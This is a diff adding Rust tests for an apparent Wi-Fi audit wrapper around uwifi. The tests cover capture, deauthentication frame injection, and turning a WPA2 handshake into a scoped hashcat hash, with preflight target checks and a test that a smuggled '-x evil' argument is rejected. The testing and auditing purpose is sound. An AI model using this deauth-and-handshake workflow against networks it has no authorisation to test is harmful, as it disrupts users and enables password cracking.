+            b"#!/bin/bash\nprev=\"\"\nfor a in \"$@\"; do\n  if [ \"$prev\" = \"-w\" ]; then printf '%s\\n' \"$@\" > \"$a.argv\"; : > \"$a\"; fi\n  prev=\"$a\"\ndone\necho stub ok\n",
+        )
+        .unwrap();
+        fs::set_permissions(&script, fs::Permissions::from_mode(0o755)).unwrap();
+        (Tools { uwifi: script, fw: fw.clone() }, dir)
+    }
+
+    fn argv_for(w: &Path) -> Vec<String> {
+        fs::read_to_string(format!("{}.argv", w.display()))
+            .unwrap_or_default()
+            .lines()
+            .map(|s| s.to_string())
+            .collect()
+    }
+
+    #[test]
+    fn capture_puts_globals_before_the_subcommand() {
+        let (t, dir) = stub_tools("cap");
+        let out = dir.join("scan.pcap");
+        capture(&t, Some(1), 5, "PL", &out).expect("stub capture should succeed");
+        let a = argv_for(&out);
+        // uwifi parses global options BEFORE the verb; the reverse silently ignores them
+        assert_eq!(a[0], "-F", "{a:?}");
+        assert_eq!(a[1], t.fw.display().to_string(), "firmware must be passed explicitly");
+        let verb = a.iter().position(|x| x == "capture").expect("subcommand present");
+        assert!(
+            a[..verb].iter().any(|x| x == "-C") && a[..verb].iter().any(|x| x == "-c"),
+            "globals ended up after the verb: {a:?}"
+        );
+        assert!(a.contains(&"2412".to_string()) || a.contains(&"1".to_string()), "channel carried: {a:?}");
+        assert!(a.contains(&"-T".to_string()) && a.contains(&"5".to_string()));
+        assert!(out.is_file(), "capture reports success only if the pcap exists");
+        fs::remove_dir_all(&dir).ok();
+    }
+
+    #[test]
+    fn survey_without_a_locked_channel_hops_bands() {
+        let (t, dir) = stub_tools("hop");
+        let out = dir.join("scan.pcap");
+        capture(&t, None, 5, "PL", &out).unwrap();
+        let a = argv_for(&out);
+        assert!(a.contains(&"-b".to_string()) && a.contains(&"2,5".to_string()), "{a:?}");
+        assert!(!a.iter().any(|s| s == "-c"), "no channel lock when hopping: {a:?}");
+        fs::remove_dir_all(&dir).ok();
+    }
+
+    #[test]
+    fn an_empty_result_names_the_actual_failure_mode() {
+        let t = "aa:aa:aa:aa:aa:aa".to_string();
+        let c = "bb:bb:bb:bb:bb:bb".to_string();
+        // still associated => the frames did nothing: a genuine finding about the AP
+        assert_eq!(classify_empty(&t, &c, &[(c.clone(), t.clone())], true), EmptyReason::StillAssociated);
+        // moved to a BSS we CAN hear => the handshake exists, the scope filter dropped it
+        assert_eq!(
+            classify_empty(&t, &c, &[(c.clone(), "cc:cc:cc:cc:cc:cc".to_string())], true),
+            EmptyReason::Roamed("cc:cc:cc:cc:cc:cc".to_string())
+        );
+        // client gone from everywhere heard, target still there => reauth happened out of earshot
+        assert_eq!(
+            classify_empty(&t, &c, &[("dd:dd:dd:dd:dd:dd".to_string(), t.clone())], true),
+            EmptyReason::ClientUnheard
+        );
+        // the target itself vanished => channel moved
+        assert_eq!(classify_empty(&t, &c, &[], false), EmptyReason::TargetGone);
+        // the four messages must be distinct; one generic string is what made this a lost afternoon
+        let reasons = vec![
+            EmptyReason::StillAssociated,
+            EmptyReason::Roamed("cc:cc:cc:cc:cc:cc".into()),
+            EmptyReason::ClientUnheard,
+            EmptyReason::TargetGone,
+        ];
+        let msgs: Vec<String> = reasons.iter().map(|r| explain_empty(r, &t, &c, "PL")).collect();
+        let uniq: std::collections::HashSet<&String> = msgs.iter().collect();
+        assert_eq!(uniq.len(), 4, "explanations collapsed into one: {msgs:?}");
+        assert!(msgs[1].contains("cc:cc:cc:cc:cc:cc"), "must name the BSS to re-aim at");
+        assert!(msgs[0].contains("still associated"));
+    }
+
+    #[test]
+    fn a_quiet_channel_is_not_reported_as_a_broken_radio() {
+        use std::os::unix::fs::PermissionsExt;
+        let dir = std::env::temp_dir().join(format!("uwifi-quiet-{}", std::process::id()));
+        fs::create_dir_all(dir.join("firmware")).unwrap();
+        let mk = |body: &str| {
+            let s = dir.join("uwifi");
+            fs::write(&s, format!("#!/bin/bash\n{body}\nexit 0\n")).unwrap();
+            fs::set_permissions(&s, fs::Permissions::from_mode(0o755)).unwrap();
+            Tools { uwifi: s, fw: dir.join("firmware") }
+        };
+        let out = dir.join("q.pcap");
+        // opens fine, hears nothing, writes no pcap (uwifi creates it lazily)
+        let e = capture(&mk("echo Opening adapter 0 and loading firmware..."), Some(9), 2, "PL", &out)
+            .expect_err("no file must be an error");
+        assert!(e.contains("no frames at all were heard"), "{e}");
+        assert!(e.contains("NOT a broken adapter") || e.contains("NOT a blocked"), "{e}");
+        // a real device failure must NOT be described as an empty channel
+        let e2 = capture(
+            &mk("echo 'could not open adapter 0: could not claim interface 0: Access denied' 1>&2"),
+            Some(9), 2, "PL", &out,
+        )
+        .expect_err("device failure must surface");
+        assert!(e2.contains("adapter unavailable"), "{e2}");
+        fs::remove_dir_all(&dir).ok();
+    }
+
+    #[test]
+    fn an_invalid_country_is_never_forwarded_as_an_argument() {
+        let (t, dir) = stub_tools("cc");
+        let out = dir.join("scan.pcap");
+        capture(&t, Some(1), 3, "-x evil", &out).unwrap();
+        let a = argv_for(&out);
+        assert!(!a.iter().any(|s| s == "-C"), "{a:?}");
+        assert!(!a.iter().any(|s| s.contains("evil")), "{a:?}");
+        fs::remove_dir_all(&dir).ok();
+    }
+
+    #[test]
+    fn inject_replays_the_frame_file_and_records_rx_in_the_same_run() {
+        let (t, dir) = stub_tools("inj");
+        let frames = dir.join("deauth.pcap");
+        fs::write(&frames, write_pcap(&[deauth_frame(
+            [0x02, 0x00, 0x5e, 0x10, 0x00, 0xa2],
+            [0x02, 0x00, 0x5e, 0x10, 0x00, 0xa1],
+            0,
+        )])).unwrap();
+        let out = dir.join("inj-rx.pcap");
+        inject_record(&t, 1, "PL", &frames, 1, 300, &out).unwrap();
+        let a = argv_for(&out);
+        let verb = a.iter().position(|x| x == "inject").expect("subcommand present");
+        assert!(a[..verb].iter().any(|x| x == "-c"), "inject needs a channel: {a:?}");
+        assert!(a.contains(&"-r".to_string()) && a.contains(&"-w".to_string()), "{a:?}");
+        // -n 0 stops at the end of the replay file; a positive count here means "send forever"
+        let n = a.iter().position(|x| x == "-n").expect("-n present");
+        assert_eq!(a[n + 1], "0", "{a:?}");
+        assert!(out.is_file(), "the record-while-transmitting pcap is what removes the blind spot");
+        fs::remove_dir_all(&dir).ok();
+    }
+
+    #[test]
+    fn a_run_that_produces_no_capture_is_an_error_not_an_empty_success() {
+        // the whole reason native_handshake can trust its input: silence from uwifi must not read as
+        // "captured nothing, but fine"
+        let dir = std::env::temp_dir().join(format!("uwifi-null-{}", std::process::id()));
+        fs::create_dir_all(dir.join("firmware")).unwrap();
+        let script = dir.join("uwifi");
+        fs::write(&script, "#!/bin/bash\nexit 0\n").unwrap();
+        use std::os::unix::fs::PermissionsExt;
+        fs::set_permissions(&script, fs::Permissions::from_mode(0o755)).unwrap();
+        let t = Tools { uwifi: script, fw: dir.join("firmware") };
+        let out = dir.join("missing.pcap");
+        let e = capture(&t, Some(1), 2, "PL", &out).expect_err("no file means failure");
+        assert!(!e.is_empty());
+        fs::remove_dir_all(&dir).ok();
+    }
+
+    #[test]
+    #[ignore = "needs the real uwifi build and the card to be reported (not necessarily free)"]
+    fn the_real_helper_accepts_our_argv_and_fails_at_the_device_not_at_our_flags() {
+        // This is the strongest statement available while another driver owns the card. It runs the
+        // EXACT argv the wrapper would send through the REAL uwifi binary: if my option set or order
+        // were wrong, uwifi prints a usage/unrecognized-option error and exits before touching USB.
+        // Reaching the claim/open stage therefore proves the wrapper talks to the tool correctly -
+        // it only leaves the device outcome unproven, which is the part that needs the card free.
+        let t = discover().expect("uwifi not built - run the Kismet userspace-wifi make");
+        let pcap = std::env::temp_dir().join(format!("wa-argv-{}.pcap", std::process::id()));
+        let _ = fs::remove_file(&pcap);
+        let tail: Vec<String> = vec![
+            "capture".into(), "-T".into(), "2".into(), "-w".into(), pcap.display().to_string(),
+        ];
+        let (o, e, ok) = capped(&t.uwifi, &uwifi_args(&t, &tail, Some(1), "PL"), Duration::from_secs(60));
+        let all = format!("{o}{e}");
+        fs::remove_file(&pcap).ok();
+        for bad in ["usage:", "unrecognized", "invalid option", "Unknown option"] {
+            assert!(!all.to_ascii_lowercase().contains(bad), "our argv was rejected ({bad}):\n{all}");
+        }
+        if ok {
+            // card was free and the capture worked: that is the live path, fully verified
+            println!("live capture succeeded - the wrapper's radio path is verified end to end");
+            return;
+        }
+        assert!(
+            all.contains("claim") || all.contains("could not open") || all.contains("Access denied")
+                || all.contains("No such device"),
+            "uwifi failed for a reason we do not understand:\n{all}"
+        );
+    }
+
+    /// A uwifi stand-in that replays the captures recorded from the real card on 2026-11-29:
+    /// `capture` yields the busy-channel pcap, `inject` yields the pcap that actually contained the
+    /// rejoin handshake. Everything downstream - tshark, hcxpcapngtool, scoping, file permissions,
+    /// the JSON the GUI parses - is the real thing.
+    fn replay_tools(tag: &str) -> (Tools, PathBuf) {
+        use std::os::unix::fs::PermissionsExt;
+        let dir = std::env::temp_dir().join(format!("uwifi-replay-{tag}-{}", std::process::id()));
+        let fw = dir.join("firmware");
+        fs::create_dir_all(&fw).unwrap();
+        let script = dir.join("uwifi");
+        fs::write(
+            &script,
+            r#"#!/bin/bash
+if [[ " $* " == *" list "* ]]; then
+  printf 'index interface    driver     usb id     usb path     speed\n'
+  printf '0     mt76x2-0     mt76x2u    0e8d:7612  0-2          5Gbps\n'
+  exit 0
+fi
+prev=""
+for a in "$@"; do
+  if [ "$prev" = "-w" ]; then
+    case " $* " in
+      *" inject "*) cp /tmp/uwifi-cap/inj.pcap "$a" ;;
+      *)            cp /tmp/uwifi-cap/join.pcap "$a" ;;
+    esac
+  fi
+  prev="$a"
+done
+echo "sent 4 frames in 1.7s, 4 status reports, 0 acked; received 4902 frames"
+exit 0
+"#,
+        )
+        .unwrap();
+        fs::set_permissions(&script, fs::Permissions::from_mode(0o755)).unwrap();
+        (Tools { uwifi: script, fw: fw.clone() }, dir)
+    }
+
+    fn private_dir(p: PathBuf) -> PathBuf {
+        use std::os::unix::fs::PermissionsExt;
+        fs::create_dir_all(&p).unwrap();
+        fs::set_permissions(&p, fs::Permissions::from_mode(0o700)).unwrap();
+        p
+    }
+
+    #[test]
+    #[ignore = "replays the captures recorded from the MT7612U on 2026-11-29"]
+    fn preflight_allows_the_real_target_and_blocks_one_that_is_not_there() {
+        let (t, dir) = replay_tools("pre");
+        let work = private_dir(dir.join("w"));
+        // join.pcap really contains the Sagemcom target on ch1, so the lock is confirmed
+        preflight_channel(&t, 1, "02:00:5e:10:00:a1", "PL", &work).expect("target must be confirmed");
+        // a BSSID absent from that channel must stop the run BEFORE any frame is sent
+        let e = preflight_channel(&t, 1, "de:ad:be:ef:00:01", "PL", &work)
+            .expect_err("an unheard target must not be transmitted at");
+        assert!(e.contains("was not heard on channel 1"), "{e}");
+        assert!(e.contains("nothing was transmitted"), "{e}");
+        // chan 0 is never a valid transmit lock
+        assert!(preflight_channel(&t, 0, "02:00:5e:10:00:a1", "PL", &work).is_err());
+        fs::remove_dir_all(&dir).ok();
+    }
+
+    #[test]
+    #[ignore = "replays the captures recorded from the MT7612U on 2026-11-29"]
+    fn run_with_finishes_a_native_handshake_job_end_to_end() {
+        // NOTE ON STABILITY: this drives the real tshark and the real hcxpcapngtool as child
+        // processes, so unlike the unit tests it depends on machine load. It failed three times in a
+        // row (exit 1) while live uwifi captures were running on the same machine, then passed 5/5 in
+        // parallel and 1/1 alone once they stopped. Reproduce with --test-threads=1 before believing a
+        // failure here; the exit code alone does not say which stage gave up, and the harness prints
+        // the job's own diagnostics on failure.
+        recorded("join.pcap");
+        recorded("inj.pcap");
+        let (t, dir) = replay_tools("e2e");
+        let out = private_dir(dir.join("captures"));
+        let cfg = Cfg {
+            bssid: "02:00:5e:10:00:a1".to_string(),
+            chan: 1,
+            secs: 2,
+            auto: "2".to_string(),
+            country: "PL".to_string(),
+            out: out.clone(),
+            ..Default::default()
+        };
+        // the operator's pick, piped exactly as the GUI pipes it
+        let code = run_with(
+            &t,
+            &cfg,
+            || "02:00:5e:10:00:a2".to_string(),
+        );
+        assert_eq!(code, 0, "the job did not complete");
+        let hashes: Vec<PathBuf> = fs::read_dir(&out)
+            .map(|rd| rd.filter_map(|e| e.ok()).map(|e| e.path()).filter(|p| p.extension().map(|x| x == "22000").unwrap_or(false)).collect())
+            .unwrap_or_default();
+        assert_eq!(hashes.len(), 1, "expected exactly one hash file, found {hashes:?}");
+        let meta = fs::metadata(&hashes[0]).unwrap();
+        assert_eq!(meta.permissions().mode() & 0o777, 0o600, "a capture file must be owner-only");
+        let body = fs::read_to_string(&hashes[0]).unwrap();
+        assert!(body.starts_with("WPA*02*"), "expected a handshake hash, got {body}");
+        assert_eq!(scope_22000(&body, "02:00:5e:10:00:a1").len(), 1);
+        assert!(scope_22000(&body, "de:ad:be:ef:00:01").is_empty(), "must not carry other BSSIDs");
+        // the temp work dir must not survive the run
+        assert_eq!(fs::read_dir(&out).map(|rd| rd.count()).unwrap_or(0), 1, "work dir left behind");
+        fs::remove_dir_all(&dir).ok();
+    }
+
+    #[test]
+    #[ignore = "replays the captures recorded from the MT7612U on 2026-11-29"]
+    fn json_output_still_matches_what_the_gui_parses() {
+        // The GUI hand-parses bssid/essid/channel/signal/clients_macs off wifi-audit's stdout; this
+        // pins that contract against REAL decoded frames, because a renamed key or a MAC that stops
+        // being normalized shows up here rather than as an empty target list.
+        let (rows, aps, stas) = survey_from_pcap(&recorded("live.pcap")).unwrap();
+        assert!(!rows.is_empty());
+        let json = aps_to_json(&aps, &stas);
+        assert!(json.starts_with("{\"aps\":["), "{json}");
+        assert!(json.contains("\"bssid\":\"02:00:5e:10:00:a1\""));
+        assert!(json.contains("\"essid\":\"LAB_WIFI_ROUTER_2.4\""));
+        assert!(json.contains("\"raw_akm\":\"1027074\""));
+        // a busy channel lists many stations, so assert membership rather than an exact array
+        assert!(
+            json.contains("\"02:00:5e:10:00:a2\""),
+            "the picked client must appear in clients_macs: {json}"
+        );
+        // count and list must never disagree
+        for a in &aps {
+            let n = stas.iter().filter(|(_, b)| *b == a.bssid).count();
+            assert!(json.contains(&format!("\"clients\":{n},")), "count mismatch for {}", a.bssid);
+        }
+    }
+
+    // ---- integration, against frames recorded from THIS card on 2026-11-29.
+    // Ignored by default because /tmp does not survive forever. Run them explicitly with:
+    //   cargo test --release -- --ignored native::
+    // They PANIC when the captures are gone rather than passing vacuously - a hardware test that
+    // silently skips is worse than one that was never written.
+
+    const REAL_TARGET: &str = "02:00:5e:10:00:a1";
+    const REAL_SSID: &str = "LAB_WIFI_ROUTER_2.4";
+
+    fn recorded(name: &str) -> PathBuf {
+        let p = PathBuf::from("/tmp/uwifi-cap").join(name);
+        assert!(
+            p.is_file(),
+            "missing {} - re-record it with uwifi capture, or delete this test; do not let it pass \
+             by absence",
+            p.display()
+        );
+        p
+    }
+
+    #[test]
+    #[ignore = "needs the captures recorded from the MT7612U on 2026-11-29"]
+    fn decodes_real_frames_recorded_from_this_card() {
+        // This is the field-name check the unit tests cannot make: it runs the production decode
+        // path over genuine radiotap from uwifi, so a renamed tshark field or a wrong nibble mask
+        // fails HERE instead of showing the operator an empty survey.
+        let (rows, aps, stas) = survey_from_pcap(&recorded("live.pcap")).unwrap();
+        assert!(rows.len() > 500, "expected a busy channel, got {}", rows.len());
+        let ap = aps
+            .iter()
+            .find(|a| a.bssid == REAL_TARGET)
+            .unwrap_or_else(|| panic!("target BSS absent from its own capture; saw {} APs", aps.len()));
+        assert_eq!(ap.essid, REAL_SSID, "SSID must survive hex decoding intact");
+        assert_eq!(ap.channel, 1);
+        assert_eq!(ap.akm, "PSK", "1027074 is 00-0f-ac:2");
+        assert_eq!(ap.privacy, "WPA2");
+        let sig = ap.signal.expect("radiotap carries a signal value");
+        assert!((-95..0).contains(&sig), "implausible signal {sig}");
+        // and the station we deauthed must show up as associated to THIS bss
+        assert!(
+            stas.iter().any(|(_, b)| b == REAL_TARGET),
+            "no station resolved onto the target BSS"
+        );
+        // every reported BSSID must be MAC-shaped: a shifted column would put an ESSID here
+        assert!(aps.iter().all(|a| normalize_mac(&a.bssid).is_some()));
+    }
+
+    #[test]
+    #[ignore = "needs the inject+capture pair recorded from the MT7612U on 2026-11-29"]
+    fn turns_a_real_deauth_rejoin_into_a_scoped_hash() {
+        // inj.pcap was recorded BY the inject process (no blind spot) and join.pcap caught the tail
+        // of the reconnect; together they are the exact input native_handshake feeds hcxpcapngtool.
+        let inj = recorded("inj.pcap");
+        let join = recorded("join.pcap");
+        let work = std::env::temp_dir().join(format!("wa-native-test-{}", std::process::id()));
+        fs::create_dir_all(&work).unwrap();
+        let (hashes, conv) = to_22000(&[&inj, &join], &work);
+        let scoped = scope_22000(&hashes, REAL_TARGET);
+        let _ = fs::remove_dir_all(&work);
+        // Do NOT assert on the word "error" in this output: hcxpcapngtool's benign informational
+        // lines include "EAPOL ANONCE error corrections (NC)...... not detected". The real signal is
+        // whether a scoped hash came out, which is asserted below.
+        assert!(
+            !conv.contains("Cannot open") && !conv.contains("ERROR: cannot"),
+            "hcxpcapngtool could not process the captures: {conv}"
+        );
+        assert!(!scoped.is_empty(), "no hash scoped to the target; full output:\n{hashes}");
+        assert!(scoped.iter().all(|l| l.starts_with("WPA*02*")), "expected a 4-way handshake");
+        // and nothing for a different BSS may survive scoping
+        assert!(scope_22000(&hashes, "de:ad:be:ef:00:01").is_empty());
+    }
+}
